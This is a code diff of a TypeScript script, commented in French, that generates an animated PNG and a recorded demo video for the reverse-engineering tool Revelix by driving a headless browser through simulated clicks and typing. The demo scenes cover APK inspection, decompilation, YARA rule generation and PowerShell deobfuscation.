+  await term('16-cli-signature', 'revelix signature libtermux.so Java_com_termux_terminal_JNI_createSubprocess', run(['signature', 'libtermux.so', 'Java_com_termux_terminal_JNI_createSubprocess']), 'Unique byte signatures', 'IDA, x64dbg, C and YARA forms — found again in the next version');
+
+  // ---------- Animation APNG (README) ----------
+  function crc32(b: Buffer) { let c2 = ~0; for (const x of b) { c2 ^= x; for (let k = 0; k < 8; k++) c2 = (c2 >>> 1) ^ (0xedb88320 & -(c2 & 1)); } return ~c2 >>> 0; }
+  const chunk = (t: string, d: Buffer) => { const l = Buffer.alloc(4); l.writeUInt32BE(d.length); const td = Buffer.concat([Buffer.from(t, 'latin1'), d]); const cr = Buffer.alloc(4); cr.writeUInt32BE(crc32(td)); return Buffer.concat([l, td, cr]); };
+  const apng = (frames: { rgba: Uint8Array; w: number; h: number }[], delayMs: number): Buffer => {
+    const { w, h } = frames[0], parts = [Buffer.from([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a])];
+    const ih = Buffer.alloc(13); ih.writeUInt32BE(w, 0); ih.writeUInt32BE(h, 4); ih[8] = 8; ih[9] = 6; parts.push(chunk('IHDR', ih));
+    const ac = Buffer.alloc(8); ac.writeUInt32BE(frames.length, 0); ac.writeUInt32BE(0, 4); parts.push(chunk('acTL', ac));
+    let seq = 0;
+    frames.forEach((f, i) => {
+      const fc = Buffer.alloc(26); fc.writeUInt32BE(seq++, 0); fc.writeUInt32BE(w, 4); fc.writeUInt32BE(h, 8); fc.writeUInt32BE(0, 12); fc.writeUInt32BE(0, 16); fc.writeUInt16BE(delayMs, 20); fc.writeUInt16BE(1000, 22); fc[24] = 0; fc[25] = 0; parts.push(chunk('fcTL', fc));
+      const raw = Buffer.alloc((w * 4 + 1) * h); for (let y = 0; y < h; y++) { raw[y * (w * 4 + 1)] = 0; Buffer.from(f.rgba.buffer, f.rgba.byteOffset + y * w * 4, w * 4).copy(raw, y * (w * 4 + 1) + 1); }
+      const z = deflateSync(raw, { level: 9 });
+      if (i === 0) parts.push(chunk('IDAT', z)); else { const s = Buffer.alloc(4); s.writeUInt32BE(seq++); parts.push(chunk('fdAT', Buffer.concat([s, z]))); }
+    });
+    parts.push(chunk('IEND', Buffer.alloc(0)));
+    return Buffer.concat(parts);
+  };
+  const pick = ['02-pseudo-c', '01-android', '05-rust', '12-yara-gen', '13-deobfuscate', '03-graph', '09-cli-call-args', '07-tools'];
+  const frames = pick.map((n) => readPng(shots.find((s) => s.name === n)!.small));
+  writeFileSync(join(OUT, 'demo.png'), apng(frames, 2600));
+  console.log('animation demo.png', frames.length, 'images');
 }
-const pick = ['02-pseudo-c', '01-android', '05-rust', '03-graph', '09-cli-call-args', '07-tools'];
-const frames = pick.map((n) => readPng(shots.find((s) => s.name === n)!.small));
-writeFileSync(join(OUT, 'demo.png'), apng(frames, 2600));
-console.log('animation demo.png', frames.length, 'images');
 
-// ---------- Vidéo de présentation (enregistrée dans le navigateur) ----------
-await c.send('Page.navigate', { url: 'about:blank' }); await sleep(500);
-const scenes = shots.map((s) => ({ src: 'data:image/png;base64,' + s.png.toString('base64'), caption: s.caption, sub: s.sub }));
-const icon = existsSync(join(ROOT, 'src', 'ui', 'web', 'icon.svg')) ? readFileSync(join(ROOT, 'src', 'ui', 'web', 'icon.svg'), 'utf8') : '';
-const video = await ev(`(async () => {
-  const scenes = ${JSON.stringify(scenes)}, W = 1920, H = 1080, cv = document.createElement('canvas'); cv.width = W; cv.height = H; document.body.append(cv);
-  const g = cv.getContext('2d'), imgs = await Promise.all(scenes.map((s) => new Promise((r) => { const i = new Image(); i.onload = () => r(i); i.src = s.src; })));
-  const logo = await new Promise((r) => { const i = new Image(); i.onload = () => r(i); i.onerror = () => r(null); i.src = 'data:image/svg+xml;base64,' + btoa(unescape(encodeURIComponent(${JSON.stringify(icon)}))); });
-  const types = ['video/mp4;codecs=avc1.640028', 'video/mp4', 'video/webm;codecs=vp9', 'video/webm'], type = types.find((t) => MediaRecorder.isTypeSupported(t));
-  const rec = new MediaRecorder(cv.captureStream(30), { mimeType: type, videoBitsPerSecond: 3_500_000 }), parts = [];
-  rec.ondataavailable = (e) => e.data.size && parts.push(e.data);
-  const bg = () => { const gr = g.createLinearGradient(0, 0, W, H); gr.addColorStop(0, '#0b1020'); gr.addColorStop(1, '#1b1446'); g.fillStyle = gr; g.fillRect(0, 0, W, H); };
-  const card = (t, alpha, title, sub, extra) => { bg(); g.globalAlpha = alpha; if (logo) g.drawImage(logo, W / 2 - 80, H / 2 - 260, 160, 160); g.fillStyle = '#fff'; g.textAlign = 'center'; g.font = '700 120px "Segoe UI", system-ui, sans-serif'; g.fillText(title, W / 2, H / 2 + 20); g.font = '400 44px "Segoe UI", system-ui, sans-serif'; g.fillStyle = '#b8c7ff'; g.fillText(sub, W / 2, H / 2 + 100); if (extra) { g.font = '400 34px Consolas, monospace'; g.fillStyle = '#7ee787'; g.fillText(extra, W / 2, H / 2 + 190); } g.globalAlpha = 1; };
-  const scene = (i, t, alpha) => { const im = imgs[i], z = 1 + 0.05 * t, w = 1600 * z, h = 900 * z, x = (W - w) / 2, y = (H - 120 - h) / 2 + 10; bg(); g.globalAlpha = alpha; g.shadowColor = '#0009'; g.shadowBlur = 50; g.drawImage(im, x, y, w, h); g.shadowBlur = 0; g.fillStyle = '#0b1020e6'; g.fillRect(0, H - 150, W, 150); g.textAlign = 'left'; g.fillStyle = '#fff'; g.font = '700 50px "Segoe UI", system-ui, sans-serif'; g.fillText(scenes[i].caption, 90, H - 82); g.fillStyle = '#9fb3ff'; g.font = '400 32px "Segoe UI", system-ui, sans-serif'; g.fillText(scenes[i].sub, 92, H - 34); g.globalAlpha = 1; };
-  const plan = [{ d: 4000, f: (t) => card(t, Math.min(1, 0.45 + t * 2), 'Revelix', 'Reverse engineer anything — natively, with AI', '') }, ...scenes.map((_, i) => ({ d: 4600, f: (t) => scene(i, t, Math.min(1, t * 6, (1 - t) * 8)) })), { d: 5500, f: (t) => card(t, Math.min(1, t * 3), 'Revelix', 'Open source · MIT · Node.js · no Java, no Python', 'github.com/isneoz1/revelix') }];
-  rec.start(500);
-  for (const p of plan) { const t0 = performance.now(); for (;;) { const t = (performance.now() - t0) / p.d; if (t >= 1) break; p.f(t); await new Promise((r) => requestAnimationFrame(r)); } }
-  rec.stop(); await new Promise((r) => (rec.onstop = r));
-  const blob = new Blob(parts, { type }), buf = new Uint8Array(await blob.arrayBuffer());
-  let s = ''; for (let i = 0; i < buf.length; i += 0x8000) s += String.fromCharCode(...buf.subarray(i, i + 0x8000));
-  return { type, data: btoa(s) };
-})()`, 400_000);
-const ext = String(video.type).startsWith('video/mp4') ? 'mp4' : 'webm';
-writeFileSync(join(OUT, `revelix-demo.${ext}`), Buffer.from(video.data, 'base64'));
-console.log('vidéo', `revelix-demo.${ext}`, video.type, Math.round(Buffer.from(video.data, 'base64').length / 1024), 'Ko');
+// ---------- Vidéo : une vraie session d'utilisation ----------
+if (!flag('no-video')) {
+  await viewport(VW, VH);
+  await c.send('Page.navigate', { url: url.replace(/#.*$/, '') + '#' + (url.split('#')[1] ?? '') }); await sleep(2500);
+  await ev(`(async () => { if (document.documentElement.dataset.theme !== 'dark') window.revelix.theme(); return true; })()`); await sleep(400);
+  const icon = existsSync(join(ROOT, 'src', 'ui', 'web', 'icon.svg')) ? 'data:image/svg+xml;base64,' + readFileSync(join(ROOT, 'src', 'ui', 'web', 'icon.svg')).toString('base64') : '';
+  // Images de l'écran : écrites sur disque au fil de l'eau (heure d'affichage de chacune)
+  const FR = join(TMP, 'frames'); mkdirSync(FR, { recursive: true });
+  const times: { t: number; f: string }[] = [];
+  c.on('Page.screencastFrame', (p: any) => { const f = `${String(times.length).padStart(6, '0')}.jpg`; writeFileSync(join(FR, f), Buffer.from(p.data, 'base64')); times.push({ t: p.metadata.timestamp, f }); c.send('Page.screencastFrameAck', { sessionId: p.sessionId }).catch(() => undefined); });
+  // Gestes humains : déplacements courbes, clics, saisie irrégulière, raccourcis montrés à l'écran
+  let seed = 20261127; const rnd = () => ((seed = (Math.imul(seed, 1103515245) + 12345) >>> 0) >>> 8) / 16777216;
+  const H_ = {
+    move: async (x: number, y: number) => { const [cx, cy] = await ev('window.__h.at()'); const d = Math.hypot(x - cx, y - cy), ms = Math.round(Math.min(1150, 320 + d * 0.5 + rnd() * 120)); await ev(`window.__h.move(${x}, ${y}, ${ms})`, 10_000); await c.send('Input.dispatchMouseEvent', { type: 'mouseMoved', x, y }); },
+    click: async (x: number, y: number, count = 1) => {
+      await H_.move(x, y); await sleep(110 + rnd() * 120);
+      for (let i = 1; i <= count; i++) { await ev('window.__h.ripple()'); await c.send('Input.dispatchMouseEvent', { type: 'mousePressed', x, y, button: 'left', buttons: 1, clickCount: i }); await sleep(70 + rnd() * 40); await c.send('Input.dispatchMouseEvent', { type: 'mouseReleased', x, y, button: 'left', buttons: 0, clickCount: i }); if (i < count) await sleep(90); }
+    },
+    find: async (sel: string, text = '', nth = 0) => {
+      for (let i = 0; i < 60; i++) { const r = await ev(`window.__h.rect(${JSON.stringify(sel)}, ${JSON.stringify(text)}, ${nth})`); if (r) return r as number[]; await sleep(200); }
+      // Diagnostic : image de l'écran et éléments visibles, pour corriger le scénario
+      writeFileSync(join(OUT, 'echec-video.png'), Buffer.from((await c.send('Page.captureScreenshot', { format: 'png' })).data, 'base64'));
+      console.error('vue :', await ev(`(() => [...document.querySelectorAll('#view *')].filter((e) => e.children.length === 0 && e.getBoundingClientRect().height > 0).slice(0, 40).map((e) => e.tagName + '.' + e.className + ' ' + (e.textContent || e.placeholder || '').slice(0, 40)).join(' | '))()`));
+      throw new Error(`élément introuvable : ${sel} ${text}`);
+    },
+    tap: async (sel: string, text = '', nth = 0, count = 1) => { const [x, y] = await H_.find(sel, text, nth); await H_.click(Math.round(x), Math.round(y), count); },
+    type: async (s: string) => { for (const ch of s) { await c.send('Input.insertText', { text: ch }); await sleep(45 + rnd() * 85 + (ch === ' ' ? 60 : 0)); } },
+    key: async (key: string, code: string, vk: number, mods = 0, label = '', commands: string[] = []) => { if (label) await ev(`window.__h.keys(${JSON.stringify(label)})`); await c.send('Input.dispatchKeyEvent', { type: 'rawKeyDown', key, code, windowsVirtualKeyCode: vk, nativeVirtualKeyCode: vk, modifiers: mods, ...(commands.length ? { commands } : {}) }); await sleep(60); await c.send('Input.dispatchKeyEvent', { type: 'keyUp', key, code, windowsVirtualKeyCode: vk, nativeVirtualKeyCode: vk, modifiers: mods }); },
+    enter: () => H_.key('Enter', 'Enter', 13),
+    selectAll: () => H_.key('a', 'KeyA', 65, 2, '', ['selectAll']),
+    wheel: async (x: number, y: number, total: number, steps = 14) => { await H_.move(x, y); for (let i = 0; i < steps; i++) { await c.send('Input.dispatchMouseEvent', { type: 'mouseWheel', x, y, deltaX: 0, deltaY: total / steps }); await sleep(35 + rnd() * 25); } },
+    caption: (t: string, s = '') => ev(`window.__h.caption(${JSON.stringify(t)}, ${JSON.stringify(s)})`),
+  };
+  await c.send('Page.startScreencast', { format: 'jpeg', quality: 88, maxWidth: VW, maxHeight: VH, everyNthFrame: 1 });
+  const t0 = Date.now();
+  // 1. Titre
+  await ev(`window.__h.card(${JSON.stringify(icon)}, 'Revelix', 'Reverse engineer anything — natively, with AI', '')`); await sleep(3200);
+  await ev('window.__h.uncard()'); await sleep(900);
+  // 2. Ouvrir une application Android
+  await H_.caption('Open any file', 'An Android app here: Termux (open source, GPL-3.0)');
+  await H_.tap('#btn-open'); await sleep(900);
+  await H_.tap('.files button', 'termux.apk'); await idle(1200);
+  await H_.caption('Instant overview', 'Manifest, permissions, components, signatures');
+  await H_.wheel(VW / 2, VH / 2, 900, 18); await sleep(1400);
+  await H_.wheel(VW / 2, VH / 2, -900, 10); await sleep(500);
+  // 3. Bibliothèque native depuis l'APK : filtre, double-clic
+  await H_.caption('Open the native library straight from the APK', 'Files tab, type to filter, double-click to open');
+  await H_.tap('#tabs button', 'Fichiers'); await idle(1000);
+  await H_.tap('#view .grid input[type=search]'); await H_.type('x86/libtermux'); await sleep(800);
+  await H_.tap('#view .grid .r', 'lib/x86/libtermux.so', 0, 2); await idle(1500);
+  // 4. Palette : aller à une fonction
+  await H_.caption('Jump anywhere with Ctrl + K', 'Functions, tools, actions');
+  await H_.key('k', 'KeyK', 75, 2, 'Ctrl + K'); await sleep(500);
+  await H_.type('createSubprocess'); await sleep(600); await H_.enter(); await idle(2200);
+  await H_.caption('Readable C with exact JNI types', 'Recovered from the app\u2019s own bytecode · Ghidra decompiler built in');
+  await H_.wheel(VW / 2 + 100, VH / 2, 700, 16); await sleep(1800);
+  // 5. Graphe puis chaînes
+  await H_.caption('Control-flow graph', 'Every function, every path');
+  await H_.tap('#tabs button', 'Graphe'); await idle(1800); await sleep(1200);
+  await H_.caption('Strings and the code that uses them', 'URLs, paths, keys, formats — classified');
+  await H_.tap('#tabs button', 'Chaînes'); await idle(1500); await sleep(1200);
+  // 6. Générer une règle YARA depuis la page des outils
+  await H_.caption('128 tools, a click away', 'The same tools for you, your scripts and your AI');
+  await H_.tap('#btn-tools'); await sleep(900);
+  await H_.tap('.tools input[type=search]'); await H_.type('yara'); await sleep(700);
+  await H_.tap('.tools button', 'yara_gen'); await sleep(900);
+  await H_.caption('Generate a YARA rule', 'Compiled and checked by YARA-X · false positives removed against clean files');
+  await H_.tap('button.primary', 'Exécuter'); await idle(1500);
+  await H_.wheel(VW * 0.62, VH / 2, 500, 12); await sleep(1800);
+  // 7. Désobscurcir un script PowerShell, puis ses indicateurs
+  await H_.caption('Obfuscated PowerShell?', 'Open it — nothing is executed');
+  await H_.tap('#btn-open'); await sleep(900);
+  await H_.tap('.files button', 'loader.ps1'); await idle(1200);
+  await H_.tap('#btn-tools'); await sleep(700);
+  await H_.tap('.tools input[type=search]'); await H_.selectAll(); await H_.type('deobf'); await sleep(600);
+  await H_.tap('.tools button', 'deobfuscate'); await sleep(800);
+  await H_.tap('button.primary', 'Exécuter'); await idle(1500);
+  await H_.caption('Every layer unwrapped', '-EncodedCommand → Deflate stream → the real script, with its URLs');
+  await H_.wheel(VW * 0.62, VH / 2, 650, 14); await sleep(2200);
+  await H_.tap('.tools input[type=search]'); await H_.selectAll(); await H_.type('iocs'); await sleep(600);
+  await H_.tap('.tools button', 'iocs'); await sleep(800);
+  await H_.tap('button.primary', 'Exécuter'); await idle(1500);
+  await H_.caption('Indicators of compromise', 'Export to STIX 2.1, Suricata rules or CSV');
+  await sleep(2600);
+  // 8. Rust
+  await H_.caption('');
+  await H_.tap('#btn-open'); await sleep(900);
+  await H_.tap('.files button', 'rollup.node'); await idle(2500);
+  await H_.caption('Rust, decompiled and verified', 'Rollup\u2019s native module (Rust, MIT)');
+  const rf = await ev(`(async () => { const r = await window.revelix.call('rust_functions', { target: window.revelix.state.cur, origin: 'projet', limit: 2000 }); const l = Array.isArray(r?.data) ? r.data : (r?.data?.fonctions ?? []); const ok = l.filter((x) => Number(x.taille) >= 180 && Number(x.taille) <= 700); ok.sort((a, b) => Number(b.taille) - Number(a.taille)); const row = ok[0] ?? l[0]; return row ? [String(row.nom ?? row.name ?? ''), String(row.adresse)] : null; })()`);
+  if (rf) {
+    const [nm, addr] = rf as string[], part = nm.split('::').filter(Boolean).slice(-2).join('::').slice(0, 40) || addr;
+    await H_.key('k', 'KeyK', 75, 2, 'Ctrl + K'); await sleep(500); await H_.type(part); await sleep(800);
+    // Nom introuvable dans la palette (affichage différent) : on tape l'adresse, comme le ferait un humain.
+    if (!(await ev(`document.querySelectorAll('dialog .vlist .r').length`))) { await H_.selectAll(); await H_.type(addr); await sleep(800); }
+    await H_.enter(); await idle(1800);
+    await H_.tap('#tabs button', 'Rust'); await idle(3000);
+    await H_.wheel(VW / 2 + 100, VH / 2, 500, 12); await sleep(2200);
+  }
+  // 9. Terminal : les commandes tapées comme par un humain
+  await H_.caption('');
+  await c.send('Page.navigate', { url: 'data:text/html;base64,' + Buffer.from(termHtml('Terminal — revelix')).toString('base64') }); await sleep(900);
+  const typeCmd = async (cmd: string, out: string, max = 26) => {
+    await ev(`(() => { const o = document.getElementById('o'); o.insertAdjacentHTML('beforeend', '<span class="p">$</span> <span class="c" id="cmd"></span><span class="k" id="kk"></span>'); return true; })()`);
+    for (const ch of cmd) { await ev(`(() => { document.getElementById('cmd').textContent += ${JSON.stringify(ch)}; return true; })()`); await sleep(38 + rnd() * 70); }
+    await sleep(500);
+    const lines = out.replace(/\npreuve ev_\w+.*$/m, '').trimEnd().split('\n').slice(0, max);
+    await ev(`(() => { document.getElementById('kk').remove(); document.getElementById('cmd').removeAttribute('id'); return true; })()`);
+    for (const l of lines) { await ev(`(() => { const o = document.getElementById('o'); o.insertAdjacentText('beforeend', '\\n' + ${JSON.stringify(l)}); return true; })()`); await sleep(55); }
+    await ev(`(() => { document.getElementById('o').insertAdjacentText('beforeend', '\\n\\n'); return true; })()`);
+  };
+  await H_.caption('Same engine on the command line', 'Every tool, every parameter, --json for scripts');
+  await typeCmd('revelix transform blob.txt "base64 | xor 0x5a | zlib"', run(['transform', 'blob.txt', 'base64 | xor 0x5a | zlib']), 12);
+  await sleep(1800);
+  await ev(`(() => { document.getElementById('o').textContent = ''; return true; })()`);
+  await H_.caption('And for your AI agents (MCP)', 'Claude Code, Cursor, VS Code, Codex, Windsurf…');
+  await typeCmd('claude mcp add revelix -- npx -y github:isneoz1/revelix mcp', 'Added stdio MCP server revelix with command: npx -y github:isneoz1/revelix mcp\n\n  · 128 tools, 47 in the default profile + find_tools / call_tool\n  · every result carries an evidence id (ev_…) the AI can re-read\n  · nothing runs, nothing leaves your machine without permission', 10);
+  await sleep(2600);
+  await H_.caption('');
+  // 10. Fin
+  await ev(`window.__h.card(${JSON.stringify(icon)}, 'Revelix', 'Open source · MIT · no Java, no Python', 'github.com/isneoz1/revelix')`); await sleep(4200);
+  await c.send('Page.stopScreencast');
+  await sleep(500);
+  console.log('session enregistrée', Math.round((Date.now() - t0) / 1000), 's,', times.length, 'images');
+
+  // Encodage : les images rejouées à leur heure sur un canevas enregistré par MediaRecorder (H.264 si possible)
+  const list = times.map((q) => ({ t: q.t - times[0].t, f: q.f }));
+  let done: (v: { type: string; size: number }) => void;
+  const finished = new Promise<{ type: string; size: number }>((r) => (done = r));
+  function recorder(W2: number, H2: number) {
+    (async () => {
+      const list = await (await fetch('/frames.json')).json();
+      const cv = document.createElement('canvas'); cv.width = W2; cv.height = H2; document.body.append(cv);
+      const g = cv.getContext('2d') as CanvasRenderingContext2D;
+      const types = ['video/mp4;codecs=avc1.640028', 'video/mp4;codecs=avc1', 'video/mp4', 'video/webm;codecs=vp9', 'video/webm'], type = types.find((t) => MediaRecorder.isTypeSupported(t)) ?? '';
+      const rec = new MediaRecorder(cv.captureStream(30), { mimeType: type, videoBitsPerSecond: 4_500_000 }), parts: Blob[] = [];
+      rec.ondataavailable = (e) => { if (e.data.size) parts.push(e.data); };
+      // Décodage anticipé (40 images d'avance au plus) ; affichage piloté par requestAnimationFrame, seul moment où un
+      // navigateur sans fenêtre produit les images du flux du canevas.
+      const ready: (ImageBitmap | null)[] = new Array(list.length).fill(null);
+      let i = 0;
+      (async () => { for (let k = 0; k < list.length; k++) { while (k > i + 40) await new Promise((r) => setTimeout(r, 15)); ready[k] = await createImageBitmap(await (await fetch('/f/' + list[k].f)).blob()); } })();
+      while (!ready[0]) await new Promise((r) => setTimeout(r, 20));
+      g.drawImage(ready[0], 0, 0, W2, H2);
+      rec.start(1000);
+      const start = performance.now(), last = list[list.length - 1].t * 1000;
+      let shown: ImageBitmap | null = null, drawn = 0;
+      await new Promise<void>((done) => {
+        const tick = () => {
+          const el = performance.now() - start;
+          let next: ImageBitmap | null = null;
+          while (i < list.length && ready[i] && list[i].t * 1000 <= el) { if (next) next.close(); next = ready[i]; ready[i] = null; i++; }
+          if (next) { g.drawImage(next, 0, 0, W2, H2); if (shown) shown.close(); shown = next; drawn = el; }
+          // Écran immobile : l'image courante est redessinée pour que le flux ne s'interrompe pas (fin comprise)
+          else if (shown && el - drawn > 30) { g.drawImage(shown, 0, 0, W2, H2); drawn = el; }
+          if (i >= list.length && el > last + 4000) done(); else requestAnimationFrame(tick);
+        };
+        requestAnimationFrame(tick);
+      });
+      rec.stop(); await new Promise((r) => (rec.onstop = r));
+      const blob = new Blob(parts, { type });
+      await fetch('/video?type=' + encodeURIComponent(type), { method: 'POST', body: blob });
+    })();
+  }
+  const srv = createServer((req, res) => {
+    const u = new URL(req.url ?? '/', 'http://x');
+    if (u.pathname === '/') { res.writeHead(200, { 'content-type': 'text/html; charset=utf-8' }); res.end(`<!doctype html><body style="margin:0;background:#000"><script>(${recorder.toString()})(${VW}, ${VH})</script>`); return; }
+    if (u.pathname === '/frames.json') { res.writeHead(200, { 'content-type': 'application/json' }); res.end(JSON.stringify(list)); return; }
+    if (u.pathname.startsWith('/f/')) { const f = join(FR, basename(u.pathname)); if (!existsSync(f)) { res.writeHead(404); res.end(); return; } res.writeHead(200, { 'content-type': 'image/jpeg' }); res.end(readFileSync(f)); return; }
+    if (u.pathname === '/video' && req.method === 'POST') {
+      const chunks: Buffer[] = []; req.on('data', (d) => chunks.push(d)); req.on('end', () => {
+        let b = Buffer.concat(chunks);
+        const type = u.searchParams.get('type') ?? '', ext = type.startsWith('video/mp4') ? 'mp4' : 'webm';
+        // MP4 fragmenté de MediaRecorder → MP4 classique : durée exacte et déplacement libre dans tous les lecteurs
+        if (ext === 'mp4') { const r = defragment(b); b = r.mp4; console.log('MP4 remis en ordre :', r.samples, 'images,', r.seconds.toFixed(1), 's'); }
+        writeFileSync(join(OUT, `revelix-demo.${ext}`), b); res.writeHead(200); res.end('ok'); done({ type, size: b.length });
+      });
+      return;
+    }
+    res.writeHead(404); res.end();
+  });
+  await new Promise<void>((r) => srv.listen(0, '127.0.0.1', () => r()));
+  const vport = (srv.address() as any).port;
+  await c.send('Page.navigate', { url: `http://127.0.0.1:${vport}/` });
+  const v = await Promise.race([finished, sleep(600_000).then(() => { throw new Error('encodage trop long'); })]) as { type: string; size: number };
+  console.log('vidéo revelix-demo', v.type, Math.round(v.size / 1024), 'Ko,', Math.round(list[list.length - 1].t), 's');
+  srv.close();
+}
 
 await c.send('Browser.close').catch(() => undefined);
 c.close(); br.kill(); ui.kill();
+if (process.env.REVELIX_MEDIA_KEEP) console.log('dossier de travail conservé :', TMP);
+else { try { rmSync(TMP, { recursive: true, force: true }); } catch { /* fichiers encore ouverts */ } }
 process.exit(0);
